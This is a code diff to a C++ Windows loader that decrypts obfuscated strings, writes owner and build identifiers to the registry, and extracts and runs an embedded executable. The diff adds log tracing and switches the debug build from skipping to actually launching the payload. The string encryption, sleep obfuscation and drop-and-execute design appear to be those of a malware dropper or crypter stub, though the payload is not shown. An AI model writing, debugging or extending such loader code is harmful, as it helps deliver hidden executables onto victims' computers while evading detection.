@@ -5,6 +5,8 @@
 #include <random>
 #include <shlobj.h>
 #include <tlhelp32.h>
+#include <cstdio>
+#include <cstdarg>
 
 #define DECRYPTION_KEY "DECRYPTION_KEY_PLACEHOLDER"
 
@@ -668,17 +670,109 @@ void SleepObfuscated(DWORD milliseconds) {
 
 #pragma comment(linker, "/SUBSYSTEM:CONSOLE /ENTRY:mainCRTStartup")
 
-int main(int argc, char* argv[]) {
-    // Allocate console for debug output
-    AllocConsole();
-    FILE* pCout;
-    freopen_s(&pCout, "CONOUT$", "w", stdout);
-    FILE* pCin;
-    freopen_s(&pCin, "CONIN$", "r", stdin);
-    FILE* pCerr;
-    freopen_s(&pCerr, "CONOUT$", "w", stderr);
+// Trace that survives a dead console: loader_debug.log next to the exe, else %TEMP%
+static const std::wstring& LogPath() {
+    static std::wstring path;
+    if (!path.empty()) return path;
 
+    wchar_t mod[MAX_PATH];
+    DWORD n = GetModuleFileNameW(NULL, mod, MAX_PATH);
+    if (n > 0 && n < MAX_PATH) {
+        std::wstring m(mod);
+        size_t slash = m.find_last_of(L'\\');
+        if (slash != std::wstring::npos) {
+            path = m.substr(0, slash + 1) + L"loader_debug.log";
+        }
+    }
+    if (path.empty()) {
+        wchar_t tmp[MAX_PATH];
+        if (GetTempPathW(MAX_PATH, tmp) > 0) {
+            path = std::wstring(tmp) + L"loader_debug.log";
+        }
+    }
+    return path;
+}
+
+// Raw console write: independent of CRT stdio, works even if printf goes nowhere
+static void RawLine(const char* text, int len) {
+    HANDLE h = GetStdHandle(STD_OUTPUT_HANDLE);
+    DWORD mode = 0;
+    if (h == INVALID_HANDLE_VALUE || h == NULL)
+        h = CreateFileA("CONOUT$", GENERIC_WRITE, FILE_SHARE_READ | FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);
+    if (h == INVALID_HANDLE_VALUE || h == NULL) return;
+    if (!GetConsoleMode(h, &mode)) return;
+
+    DWORD written = 0;
+    WriteFile(h, text, (DWORD)len, &written, NULL);
+    WriteFile(h, "\r\n", 2, &written, NULL);
+}
+
+static void Trace(const char* fmt, ...) {
+    char buf[4096];
+    va_list ap;
+    va_start(ap, fmt);
+    int n = vsnprintf(buf, sizeof(buf), fmt, ap);
+    va_end(ap);
+    if (n <= 0) return;
+    int len = (n < (int)sizeof(buf)) ? n : (int)sizeof(buf) - 1;
+
+    RawLine(buf, len);
+
+    const std::wstring& path = LogPath();
+    if (path.empty()) return;
+    HANDLE h = CreateFileW(path.c_str(), FILE_APPEND_DATA, FILE_SHARE_READ | FILE_SHARE_WRITE,
+                           NULL, OPEN_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+    if (h == INVALID_HANDLE_VALUE) return;
+    DWORD written = 0;
+    SetFilePointer(h, 0, NULL, FILE_END);
+    WriteFile(h, buf, (DWORD)len, &written, NULL);
+    WriteFile(h, "\r\n", 2, &written, NULL);
+    CloseHandle(h);
+}
+
+static void OpenDebugConsole() {
+    // -mconsole builds already own a console; only attach when there is none.
+    if (GetConsoleWindow() == NULL) {
+        if (!AllocConsole()) {
+            AttachConsole(ATTACH_PARENT_PROCESS);
+        }
+        if (GetConsoleWindow() != NULL) {
+            FILE* fp = NULL;
+            fp = freopen("CONOUT$", "w", stdout); (void)fp;
+            fp = freopen("CONIN$", "r", stdin);   (void)fp;
+            fp = freopen("CONOUT$", "w", stderr); (void)fp;
+        }
+    }
+    setvbuf(stdout, NULL, _IONBF, 0);
+    setvbuf(stderr, NULL, _IONBF, 0);
     SetConsoleTitleW(L"DEBUG LOADER - Press Enter to Exit");
+}
+
+int main(int argc, char* argv[]);
+
+static const char* kProbeTag = "probe-v3 | unpacked | unsigned";
+
+// Earliest possible marker: runs before main, right after CRT init.
+struct StartupProbe {
+    StartupProbe() { Trace("[trace] static init reached (CRT started, before main) tag=%s", kProbeTag); }
+};
+static StartupProbe g_startupProbe;
+
+int main(int argc, char* argv[]) {
+    Trace("[trace] main() entered");
+    Trace("[trace] log: %ls", LogPath().c_str());
+
+    {
+        char boxText[1024];
+        snprintf(boxText, sizeof(boxText) - 1,
+                  "%s\n\nmain() reached.\n\npayload: %u bytes\nlog: %ls\n\nIf you can read this, the exe loads and the CRT runs.",
+                  kProbeTag, (unsigned)embedded_exe_data.size(), LogPath().c_str());
+        boxText[sizeof(boxText) - 1] = 0;
+        MessageBoxA(NULL, boxText, "DEBUG LOADER - START", MB_OK | MB_SETFOREGROUND | MB_TOPMOST | MB_ICONINFORMATION);
+    }
+
+    // Allocate console for debug output
+    OpenDebugConsole();
 
     printf("=== DEBUG LOADER STARTED ===\n\n");
 
@@ -690,6 +784,7 @@ int main(int argc, char* argv[]) {
     
     std::string auth = DecryptString(EncryptedStrings::AUTHENTICATION);
     printf("AUTHENTICATION (owner_id): %s\n", auth.c_str());
+    Trace("[trace] decrypted auth '%s'", auth.c_str());
     
     std::string BuildID = DecryptString(EncryptedStrings::BUILD_ID);
     printf("BUILD_ID: %s\n", BuildID.c_str());
@@ -704,6 +799,7 @@ int main(int argc, char* argv[]) {
         else printf("%c", c);
     }
     printf(" (length: %zu)\n", keyPath.length());
+    Trace("[trace] key path length %u", (unsigned)keyPath.length());
     
     std::string valueAuth = DecryptString(EncryptedStrings::REGISTRY_VALUE_AUTHENTICATION);
     printf("REGISTRY_VALUE_AUTHENTICATION: %s\n", valueAuth.c_str());
@@ -725,7 +821,12 @@ int main(int argc, char* argv[]) {
     
     printf("\n=== EMBEDDED EXE DATA ===\n");
     printf("Embedded exe data size: %zu bytes\n", embedded_exe_data.size());
-    
+    Trace("[trace] embedded payload %u bytes", (unsigned)embedded_exe_data.size());
+    if (embedded_exe_data.empty()) {
+        printf("[DEBUG] WARNING: payload vector is EMPTY - injection or build step failed\n");
+        Trace("[trace] ERROR payload vector empty - placeholder was not replaced");
+    }
+
     printf("\n=== WRITING TO REGISTRY ===\n");
     printf("Registry Path: HKEY_CURRENT_USER\\%s\n", keyPath.c_str());
     printf("Writing AUTHENTICATION to value '%s': %s\n", valueAuth.c_str(), auth.c_str());
@@ -735,13 +836,42 @@ int main(int argc, char* argv[]) {
     printf("Writing BUILD_ID to value '%s': %s\n", valueBuild.c_str(), BuildID.c_str());
     bool buildResult = WriteBuildIDToRegistry(BuildID);
     printf("WriteBuildIDToRegistry result: %s\n", buildResult ? "SUCCESS" : "FAILED");
-    
-    printf("\n=== SKIPPING EXECUTION ===\n");
-    printf("Debug mode: NOT executing the embedded stub\n");
-    printf("Press Enter to exit...\n");
-    
-    getchar();
-    
+    Trace("[trace] registry write auth=%d build=%d", (int)authResult, (int)buildResult);
+
+    // Debug build exercises the same drop+launch path as the release loader,
+    // otherwise a debug run proves nothing about the payload.
+    printf("\n=== EXECUTING EMBEDDED STUB ===\n");
+    Trace("[trace] calling ExtractAndExecuteExe");
+    bool launched = false;
+    if (!embedded_exe_data.empty()) {
+        launched = ExtractAndExecuteExe(auth, BuildID);
+    }
+    DWORD launchError = launched ? 0 : GetLastError();
+    printf("ExtractAndExecuteExe: %s (GetLastError=%lu)\n", launched ? "LAUNCHED" : "FAILED", (unsigned long)launchError);
+    Trace("[trace] ExtractAndExecuteExe -> %d (GetLastError=%lu)", (int)launched, (unsigned long)launchError);
+
+    printf("\nRun finished. Full trace: loader_debug.log next to the exe\n");
+    Trace("[trace] done - holding window");
+
+    {
+        char boxText[1024];
+        snprintf(boxText, sizeof(boxText) - 1,
+                  "Stub launch: %s\nGetLastError: %lu\n\nregistry auth=%d build=%d\npayload: %u bytes",
+                  launched ? "LAUNCHED" : "FAILED", (unsigned long)launchError,
+                  (int)authResult, (int)buildResult, (unsigned)embedded_exe_data.size());
+        boxText[sizeof(boxText) - 1] = 0;
+        MessageBoxA(NULL, boxText, "DEBUG LOADER - RESULT", MB_OK | MB_SETFOREGROUND | MB_TOPMOST | MB_ICONINFORMATION);
+    }
+
+    HANDLE hConsoleIn = GetStdHandle(STD_INPUT_HANDLE);
+    DWORD consoleMode = 0;
+    if (hConsoleIn != INVALID_HANDLE_VALUE && hConsoleIn != NULL && GetConsoleMode(hConsoleIn, &consoleMode)) {
+        printf("Press Enter to exit (auto-close in 20s)...\n");
+        WaitForSingleObject(hConsoleIn, 20000);
+    } else {
+        Sleep(20000);
+    }
+
     FreeConsole();
-    return 0;
+    return launched ? 0 : 1;
 }
